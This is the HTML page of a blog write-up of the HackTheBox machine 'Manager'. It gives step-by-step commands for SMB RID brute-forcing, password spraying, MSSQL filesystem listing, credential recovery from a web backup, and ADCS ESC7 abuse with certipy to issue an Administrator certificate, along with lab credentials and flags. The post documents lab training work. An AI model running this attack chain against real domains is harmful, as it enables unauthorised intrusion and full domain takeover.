@@ -1,0 +1,364 @@
+<!DOCTYPE html>
+<html lang="en" dir="auto" data-theme="dark">
+
+<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script><meta charset="utf-8">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+<meta name="robots" content="noindex, nofollow">
+<title>HTB - Manager | hallllow</title>
+<meta name="keywords" content="active-directory, mssql, adcs, esc7, password-spraying, acl-abuse">
+<meta name="description" content="HTB Manager (Medium). SMB guest access plus a RID brute and a lazy password spray land operator:operator, who has MSSQL access. From the database I list the web root with xp_dirtree, find a leftover site backup, and pull raven&#39;s creds from a hidden config file for a WinRM shell. Then ADCS ESC7: raven has ManageCA on the CA, so I grant myself the officer right, abuse the SubCA template to issue a certificate for the Administrator, and authenticate with it for domain admin.">
+<meta name="author" content="hallllow">
+<link rel="canonical" href="http://localhost:1313/posts/manager/">
+<link crossorigin="anonymous" href="/assets/css/stylesheet.c8f30aa586be0b066fdefa5936bf762cd6decb42027ffce15ff126727c5e6f33.css" integrity="sha256-yPMKpYa&#43;CwZv3vpZNr92LNbey0ICf/zhX/EmcnxebzM=" rel="preload stylesheet" as="style">
+<link rel="icon" href="http://localhost:1313/favicon.ico">
+<link rel="icon" type="image/png" sizes="16x16" href="http://localhost:1313/favicon-16x16.png">
+<link rel="icon" type="image/png" sizes="32x32" href="http://localhost:1313/favicon-32x32.png">
+<link rel="apple-touch-icon" href="http://localhost:1313/apple-touch-icon.png">
+<link rel="mask-icon" href="http://localhost:1313/safari-pinned-tab.svg">
+<meta name="theme-color" content="#2e2e33">
+<meta name="msapplication-TileColor" content="#2e2e33">
+<link rel="alternate" hreflang="en" href="http://localhost:1313/posts/manager/">
+<noscript>
+    <style>
+        #theme-toggle,
+        .top-link {
+            display: none;
+        }
+
+    </style>
+</noscript><link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cinzel+Decorative:wght@700;900&family=Cinzel:wght@500;600;700&family=JetBrains+Mono:wght@400;500&display=swap">
+
+</head>
+<body id="top">
+    <header class="header">
+    <nav class="header-nav">
+        <div class="logo">
+            <a href="http://localhost:1313/" accesskey="h" title="hallllow (Alt + H)">hallllow</a>
+        </div>
+        <ul id="menu" class="menu">
+            <li>
+                <a href="http://localhost:1313/whoami/" title="whoami">
+                    <span>whoami</span>
+                </a>
+            </li>
+            <li>
+                <a href="http://localhost:1313/posts/" title="write-ups">
+                    <span>write-ups</span>
+                </a>
+            </li>
+            <li>
+                <a href="http://localhost:1313/research/" title="research">
+                    <span>research</span>
+                </a>
+            </li>
+        </ul>
+    </nav>
+</header>
+<main class="main">
+
+<article class="post-single">
+  <header class="post-header">
+    <nav class="breadcrumbs" role="navigation" aria-label="Breadcrumb">
+            <a href="/">Home</a>
+            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+                stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevron-right">
+                <polyline points="9 18 15 12 9 6"></polyline>
+            </svg>
+            <a href="/posts/">write-ups</a>
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+        stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevron-right">
+        <polyline points="9 18 15 12 9 6"></polyline>
+    </svg>
+</nav>
+    <h1 class="post-title entry-hint-parent">
+      HTB - Manager
+    </h1>
+    <div class="post-description">
+      HTB Manager (Medium). SMB guest access plus a RID brute and a lazy password spray land operator:operator, who has MSSQL access. From the database I list the web root with xp_dirtree, find a leftover site backup, and pull raven&#39;s creds from a hidden config file for a WinRM shell. Then ADCS ESC7: raven has ManageCA on the CA, so I grant myself the officer right, abuse the SubCA template to issue a certificate for the Administrator, and authenticate with it for domain admin.
+    </div>
+    <div class="post-meta">
+
+<span title='2026-11-20 00:00:00 +0000 UTC'>November 20, 2026</span>&nbsp;·&nbsp;<span>5 min</span>&nbsp;·&nbsp;<span>hallllow</span>
+
+</div>
+  </header> 
+  <div class="post-content md-content"><p style="text-align:center">
+  <img src="featured.png" alt="Manager box" width="250">
+</p>
+<p>
+  <img src="https://img.shields.io/badge/Platform-HackTheBox-9FEF00?style=flat&logo=hackthebox&logoColor=black" alt="Platform">
+  <img src="https://img.shields.io/badge/OS-Windows-0078D6?style=flat&logo=windows&logoColor=white" alt="OS">
+  <img src="https://img.shields.io/badge/Difficulty-Medium-orange?style=flat" alt="Difficulty">
+</p>
+<blockquote>
+<p><strong>TL;DR</strong> - SMB allows guest access, so I RID-brute the users and spray their own names as passwords, which lands <code>operator:operator</code>. That account can talk to MSSQL, and from there I use <code>xp_dirtree</code> to list the web root and spot a leftover site backup. Downloading and unzipping it leaks <code>raven:R4v3nBe5tD3veloP3r!123</code> in a hidden config, giving a WinRM shell (user.txt). For root it&rsquo;s ADCS ESC7: raven has <code>ManageCA</code> on the CA, so I grant myself the officer right, enable the dangerous <code>SubCA</code> template, issue a certificate for the Administrator, and authenticate with it to get the DA hash.</p></blockquote>
+<h2 id="recon">Recon<a hidden class="anchor" aria-hidden="true" href="#recon">#</a></h2>
+<p>Started with a full port scan against the target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sV -sC -p- 10.129.103.32 -oN nmap/manager
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-nmap.png"></p>
+<p>First I went to the webpage to see if the foothold was there.</p>
+<p><img loading="lazy" src="/posts/manager/Images/Manager-webpage.png"></p>
+<p>After some inspecting there was nothing useful, so I went back to the scan for other approaches. Lately I&rsquo;ve been really enjoying netexec (an amazing tool), so I started enumerating SMB. No unauthenticated access, but the <code>guest</code> account gets you in.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.129.103.32 -u guest -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-nxcshares.png"></p>
+<p>guest can enumerate the shares but only has read on <code>IPC$</code>, which is a default share with nothing useful inside. So instead of chasing shares, I used the guest session to brute the RIDs and pull the domain users (when you can&rsquo;t list users over LDAP, RID brute over SMB is the move).</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.129.103.32 -u guest -p <span style="color:#e6db74">&#39;&#39;</span> --rid-brute
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-ridbrute.png"></p>
+<p>And there&rsquo;s a nice list of users. I saved them all to a file. I poked around for more hints but found nothing, so I went for the laziest attack in the book: build a password list from the usernames themselves (same name, a few variations) and spray it. And I got a hit.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.129.103.32 -u users.txt -p passwords.txt --no-bruteforce --continue-on-success
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-bruteforce.png"></p>
+<p><code>operator:operator</code>, a valid account. Classic. Let&rsquo;s see what it can do, and it turns out operator can reach the MSSQL server.</p>
+<p><img loading="lazy" src="/posts/manager/Images/Manager-mssqlsvs.png"></p>
+<h2 id="mssql---web-backup---raven">MSSQL -&gt; web backup -&gt; raven<a hidden class="anchor" aria-hidden="true" href="#mssql---web-backup---raven">#</a></h2>
+<p>With a lot of recon inside MSSQL I found something good. Even as a low-priv login you can use <code>xp_dirtree</code> to walk the filesystem, so I pointed it at the web root and listed the server&rsquo;s files.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-sql" data-lang="sql"><span style="display:flex;"><span><span style="color:#66d9ef">EXEC</span> xp_dirtree <span style="color:#e6db74">&#39;C:\inetpub\wwwroot&#39;</span>, <span style="color:#ae81ff">1</span>, <span style="color:#ae81ff">1</span>;
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-serverfiles.png"></p>
+<p>There was a leftover backup sitting right in the web root. Since it lives under the website, I don&rsquo;t even need the database to pull it, I can just grab it over HTTP. In this case <code>http://10.129.103.32/website-backup-27-07-23-old.zip</code> downloads the zip straight away, so I grabbed it with curl.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s http://10.129.103.32/website-backup-27-07-23-old.zip -o backup.zip
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-curl.png"></p>
+<p>I unzipped it and listed the files, and spotted a hidden one. Opening it up, there were credentials for a user we&rsquo;d already seen.</p>
+<p><img loading="lazy" src="/posts/manager/Images/Manager-creds.png"></p>
+<p><code>raven:R4v3nBe5tD3veloP3r!123</code>. Let&rsquo;s check if they&rsquo;re valid.</p>
+<p><img loading="lazy" src="/posts/manager/Images/Manager-validnxcraven.png"></p>
+<p>Valid, and good for WinRM, so let&rsquo;s grab the user flag, I bet it&rsquo;s right there.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm -i manager.htb -u raven -p <span style="color:#e6db74">&#39;R4v3nBe5tD3veloP3r!123&#39;</span>
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-user.png"></p>
+<p><code>26519380e3bad41c3f07271a1aa2bd52</code></p>
+<h2 id="privilege-escalation-adcs-esc7">Privilege escalation (ADCS ESC7)<a hidden class="anchor" aria-hidden="true" href="#privilege-escalation-adcs-esc7">#</a></h2>
+<p>I&rsquo;d already run BloodHound and marked raven as owned, but nothing jumped out there, so I went looking at ADCS with certipy to see if any template or the CA itself was vulnerable.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy find -u raven@manager.htb -p <span style="color:#e6db74">&#39;R4v3nBe5tD3veloP3r!123&#39;</span> -dc-ip 10.129.103.32 -vulnerable -stdout
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-certipy.png"></p>
+<p>And there it is, <strong>ESC7</strong>. ESC7 is when your account holds the <code>ManageCA</code> or <code>ManageCertificates</code> permission on the CA itself, and raven has <code>ManageCA</code> on <code>manager-DC01-CA</code>. On its own <code>ManageCA</code> doesn&rsquo;t let you hand out certificates, but here&rsquo;s the trick: with <code>ManageCA</code> you can just grant yourself the <code>ManageCertificates</code> (officer) right, and now you&rsquo;ve got both. From there the attack is to enable the built-in <code>SubCA</code> template (which normally nobody is allowed to enroll), request a certificate from it as the Administrator (the request gets denied, but it hands you a request ID), then use your fresh officer right to approve that denied request and retrieve the cert. End result: a certificate for the domain Administrator.</p>
+<p>So first I added raven as an officer and enabled the SubCA template.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy ca -ca <span style="color:#e6db74">&#39;manager-DC01-CA&#39;</span> -add-officer raven -u raven@manager.htb -p <span style="color:#e6db74">&#39;R4v3nBe5tD3veloP3r!123&#39;</span> -dc-ip 10.129.103.32
+</span></span><span style="display:flex;"><span>certipy ca -ca <span style="color:#e6db74">&#39;manager-DC01-CA&#39;</span> -enable-template SubCA -u raven@manager.htb -p <span style="color:#e6db74">&#39;R4v3nBe5tD3veloP3r!123&#39;</span> -dc-ip 10.129.103.32
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-cert.png"></p>
+<p><img loading="lazy" src="/posts/manager/Images/Manager-dangerous.png"></p>
+<p>Then I requested a certificate for the Administrator from the SubCA template. As expected it failed, because raven can&rsquo;t actually enroll in SubCA, but it gave me the request ID (<code>20</code>).</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy req -ca <span style="color:#e6db74">&#39;manager-DC01-CA&#39;</span> -template SubCA -upn administrator@manager.htb -u raven@manager.htb -p <span style="color:#e6db74">&#39;R4v3nBe5tD3veloP3r!123&#39;</span> -dc-ip 10.129.103.32
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-id20.png"></p>
+<p>Now I use the officer right to approve that failed request (id <code>20</code>) and retrieve the certificate, which comes out as <code>administrator.pfx</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy ca -ca <span style="color:#e6db74">&#39;manager-DC01-CA&#39;</span> -issue-request <span style="color:#ae81ff">20</span> -u raven@manager.htb -p <span style="color:#e6db74">&#39;R4v3nBe5tD3veloP3r!123&#39;</span> -dc-ip 10.129.103.32
+</span></span><span style="display:flex;"><span>certipy req -ca <span style="color:#e6db74">&#39;manager-DC01-CA&#39;</span> -retrieve <span style="color:#ae81ff">20</span> -u raven@manager.htb -p <span style="color:#e6db74">&#39;R4v3nBe5tD3veloP3r!123&#39;</span> -dc-ip 10.129.103.32
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-administratopfx.png"></p>
+<p>Then I just authenticate with the pfx to pull the Administrator&rsquo;s hash (and a TGT).</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy auth -pfx administrator.pfx -dc-ip 10.129.103.32
+</span></span></code></pre></div><p><img loading="lazy" src="/posts/manager/Images/Manager-hashes.png"></p>
+<p>And finally log in as the Administrator with the hash to grab root.</p>
+<p><img loading="lazy" src="/posts/manager/Images/Manager-rootxt.png"></p>
+<p><code>176d7f47a541d00e878e8d6f2a686e76</code></p>
+<h2 id="kill-chain-summary">Kill chain summary<a hidden class="anchor" aria-hidden="true" href="#kill-chain-summary">#</a></h2>
+<table>
+  <thead>
+      <tr>
+          <th>Phase</th>
+          <th>Vector</th>
+          <th>Result</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>Recon</td>
+          <td>SMB guest + RID brute</td>
+          <td>domain user list</td>
+      </tr>
+      <tr>
+          <td>Foothold</td>
+          <td>password spray (username = password)</td>
+          <td><code>operator:operator</code></td>
+      </tr>
+      <tr>
+          <td>Lateral</td>
+          <td>MSSQL <code>xp_dirtree</code> -&gt; web backup zip</td>
+          <td><code>raven:R4v3nBe5tD3veloP3r!123</code> (WinRM, user.txt)</td>
+      </tr>
+      <tr>
+          <td>Root</td>
+          <td>ADCS ESC7 (ManageCA -&gt; officer -&gt; SubCA)</td>
+          <td>Administrator certificate -&gt; DA (root.txt)</td>
+      </tr>
+  </tbody>
+</table>
+<h2 id="final-thoughts">Final thoughts<a hidden class="anchor" aria-hidden="true" href="#final-thoughts">#</a></h2>
+<p>Nice box. The front half is a good lesson in not overcomplicating things, I almost walked past <code>operator:operator</code> looking for something fancier, when the simplest possible spray was the answer. The ESC7 at the end is a clean one to learn because it shows that <code>ManageCA</code> alone is basically game over on a CA: even without enrollment rights, you can bootstrap the officer permission and bully a certificate out of the SubCA template. Solid Medium.</p>
+
+
+  </div>
+
+  <footer class="post-footer">
+    <ul class="post-tags">
+      <li><a href="http://localhost:1313/tags/active-directory/">Active-Directory</a></li>
+      <li><a href="http://localhost:1313/tags/mssql/">Mssql</a></li>
+      <li><a href="http://localhost:1313/tags/adcs/">Adcs</a></li>
+      <li><a href="http://localhost:1313/tags/esc7/">Esc7</a></li>
+      <li><a href="http://localhost:1313/tags/password-spraying/">Password-Spraying</a></li>
+      <li><a href="http://localhost:1313/tags/acl-abuse/">Acl-Abuse</a></li>
+    </ul>
+<nav class="paginav">
+  <a class="prev" href="http://localhost:1313/posts/reddish/">
+    <span class="title">« Prev</span>
+    <span>HTB - Reddish</span>
+  </a>
+  <a class="next" href="http://localhost:1313/posts/driver/">
+    <span class="title">Next »</span>
+    <span>HTB - Driver</span>
+  </a>
+</nav>
+
+  </footer>
+</article>
+    </main>
+    
+<footer class="footer">
+        <span>&copy; 2026 <a href="http://localhost:1313/">hallllow</a></span> · 
+
+    
+    
+    <span>
+        Powered by
+        <a href="https://gohugo.io/?utm_source=papermod" rel="noopener" target="_blank">Hugo</a> &
+        <a href="https://github.com/adityatelange/hugo-PaperMod/" rel="noopener" target="_blank">PaperMod</a>
+    </span>
+</footer>
+<a href="#top" id="top-link" class="top-link hidden" aria-label="go to top" title="Go to Top (Alt + G)" accesskey="g">
+    <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"
+        stroke-linecap="round" stroke-linejoin="round" class="feather feather-chevrons-up">
+        <polyline points="17 11 12 6 7 11"></polyline>
+        <polyline points="17 18 12 13 7 18"></polyline>
+    </svg>
+</a><div class="hw-wall" aria-hidden="true"></div>
+<div class="hw-veil" aria-hidden="true"></div>
+<canvas id="hw-snow" aria-hidden="true"></canvas>
+<script>
+(function(){
+  try{
+    document.body.classList.add('hw-on');
+    
+  }catch(e){}
+
+   
+  var els=[].slice.call(document.querySelectorAll('.hw-reveal'));
+  if(els.length){
+    if('IntersectionObserver' in window){
+      var io=new IntersectionObserver(function(en){en.forEach(function(e){if(e.isIntersecting){e.target.classList.add('in');io.unobserve(e.target);}});},{threshold:0.1});
+      els.forEach(function(e,i){e.style.transitionDelay=(i%4)*70+'ms';io.observe(e);});
+    } else { els.forEach(function(e){e.classList.add('in');}); }
+  }
+
+   
+  var c=document.getElementById('hw-snow'); if(!c) return;
+  var ctx=c.getContext('2d'), reduce=window.matchMedia&&window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+  var W=0,H=0,DPR=Math.min(window.devicePixelRatio||1,2),fl=[];
+  function resize(){W=window.innerWidth;H=window.innerHeight;c.width=W*DPR;c.height=H*DPR;ctx.setTransform(DPR,0,0,DPR,0,0);
+    var n=reduce?0:Math.round(Math.min(170,W/10)); fl=[];
+    for(var i=0;i<n;i++)fl.push({x:Math.random()*W,y:Math.random()*H,r:Math.random()*2.3+0.5,s:Math.random()*0.6+0.22,d:Math.random()*6.28,sw:Math.random()*0.8+0.2,a:Math.random()*0.45+0.3});}
+  var t0=performance.now();
+  function draw(now){var t=now-t0;ctx.clearRect(0,0,W,H);
+    for(var i=0;i<fl.length;i++){var f=fl[i];f.y+=f.s*0.9;f.x+=Math.sin(t*0.0006+f.d)*f.sw*0.4;if(f.y>H+5){f.y=-5;f.x=Math.random()*W;}if(f.x>W+5)f.x=-5;if(f.x<-5)f.x=W+5;
+      ctx.beginPath();ctx.arc(f.x,f.y,f.r,0,6.283);ctx.fillStyle='rgba(233,240,246,'+f.a+')';ctx.fill();}
+    requestAnimationFrame(draw);}
+  window.addEventListener('resize',resize);resize();
+  if(!reduce)requestAnimationFrame(draw);
+})();
+</script>
+
+
+<script>
+    let menu = document.getElementById('menu');
+    if (menu) {
+        
+        const scrollPosition = localStorage.getItem("menu-scroll-position");
+        if (scrollPosition) {
+            menu.scrollLeft = parseInt(scrollPosition, 10);
+        }
+        
+        menu.onscroll = function () {
+            localStorage.setItem("menu-scroll-position", menu.scrollLeft);
+        }
+    }
+
+    document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+        anchor.addEventListener("click", function (e) {
+            e.preventDefault();
+            var id = this.getAttribute("href").substr(1);
+            if (!window.matchMedia('(prefers-reduced-motion: reduce)').matches) {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView({
+                    behavior: "smooth"
+                });
+            } else {
+                document.querySelector(`[id='${decodeURIComponent(id)}']`).scrollIntoView();
+            }
+            if (id === "top") {
+                history.replaceState(null, null, " ");
+            } else {
+                history.pushState(null, null, `#${id}`);
+            }
+        });
+    });
+
+</script>
+<script>
+    var toplink = document.getElementById("top-link");
+    window.onscroll = function () {
+        const scrollThreshold = window.innerHeight;
+        if (document.body.scrollTop > scrollThreshold || document.documentElement.scrollTop > scrollThreshold) {
+            toplink.classList.remove("hidden");
+        } else {
+            toplink.classList.add("hidden");
+        }
+    };
+
+</script>
+<script>
+    document.querySelectorAll('pre > code').forEach((codeblock) => {
+        const container = codeblock.parentNode.parentNode;
+
+        const copybutton = document.createElement('button');
+        copybutton.classList.add('copy-code');
+        copybutton.innerHTML = 'copy';
+
+        function copyingDone() {
+            copybutton.innerHTML = 'copied!';
+            setTimeout(() => {
+                copybutton.innerHTML = 'copy';
+            }, 2000);
+        }
+
+        copybutton.addEventListener('click', (cb) => {
+            if ('clipboard' in navigator) {
+                navigator.clipboard.writeText(codeblock.textContent);
+                copyingDone();
+                return;
+            }
+
+            const range = document.createRange();
+            range.selectNodeContents(codeblock);
+            const selection = window.getSelection();
+            selection.removeAllRanges();
+            selection.addRange(range);
+            try {
+                document.execCommand('copy');
+                copyingDone();
+            } catch (e) { };
+            selection.removeRange(range);
+        });
+
+        if (container.classList.contains("highlight")) {
+            container.appendChild(copybutton);
+        } else if (container.parentNode.firstChild == container) {
+            
+        } else if (codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.nodeName == "TABLE") {
+            
+            codeblock.parentNode.parentNode.parentNode.parentNode.parentNode.appendChild(copybutton);
+        } else {
+            
+            codeblock.parentNode.appendChild(copybutton);
+        }
+    });
+</script>
+</body>
+
+</html>
